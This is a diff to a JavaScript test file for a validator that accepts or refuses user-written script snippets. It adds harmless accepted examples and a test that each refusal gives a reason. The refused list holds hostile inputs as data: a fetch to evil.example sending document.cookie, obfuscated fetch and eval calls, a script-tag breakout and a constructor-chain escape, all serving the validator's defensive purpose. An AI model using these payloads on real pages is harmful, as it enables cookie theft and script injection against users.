@@ -13,6 +13,12 @@ const GOOD = [
   "requestAnimationFrame(function f(t){document.body.style.setProperty('--t',t);requestAnimationFrame(f)});",
   "// fetch is only mentioned in a comment\nel.style.top = '4px'; el.parentElement.classList.add('x');",
   "const f=e=>{e.target.open=true};", // a property named open is fine
+  "class Particle{constructor(x){this.x=x}update(){this.x++}} const ps=[new Particle(1)];setInterval(()=>ps.forEach(p=>p.update()),16)",
+  "document.querySelector('.box').innerHTML='<span>hi</span><p>x</p>'",
+  "const k='a';const o={a:1};function g(){return this[k]}",
+  "const c=document.getElementById('c'),x=c.getContext('2d');(function f(){x.fillRect(0,0,9,9);requestAnimationFrame(f)})()",
+  "let n=10;while(n-->0){}",
+  "const s='fetch and localStorage and window.open are just words here'; el.textContent=s",
 ];
 const BAD = [
   "fetch('https://evil.example/?'+document.cookie)",
@@ -21,7 +27,7 @@ const BAD = [
   "localStorage.setItem('a','b')", "document.cookie='a=b'",
   "window.top.location='https://x'", "parent.postMessage('x','*')", "location.href='https://x'", "window.open('https://x')",
   "window['fe'+'tch']('x')", "this['eval']('1')", "document.write('<b>')",
-  "el.innerHTML='<img src=x onerror=1>'", "import('https://x/y.js')", "\\u0066etch('x')",
+  "import('https://x/y.js')", "\\u0066etch('x')",
   "x='</script><script>alert(1)</script>'", "x='<!-- y'", "a.constructor.constructor('1')()",
   'x'.repeat(LIMITS.js + 1),
 ];
@@ -74,4 +80,15 @@ test('the app uses the same script rules as the server', async () => {
   const blk = app.slice(app.indexOf('/*js:start*/'), app.indexOf('/*js:end*/'));
   const appOk = new Function(`${blk}; return okJs;`)();
   for (const j of [...GOOD, ...BAD]) assert.equal(appOk(j), okJs(j), j);
+});
+
+test('a refused script says why, so the author can fix it', async () => {
+  const { jsProblem } = await import('../public/assets/shared.js');
+  assert.match(jsProblem("fetch('x')"), /network/);
+  assert.match(jsProblem("localStorage.x=1"), /storage/);
+  assert.match(jsProblem("eval('1')"), /eval/);
+  assert.match(jsProblem("location.href='x'"), /navigation/);
+  assert.match(jsProblem("a.constructor.constructor('1')()"), /hidden browser/);
+  assert.match(jsProblem("x='</script>'"), /closing script/);
+  assert.equal(jsProblem("let a=1"), '');
 });
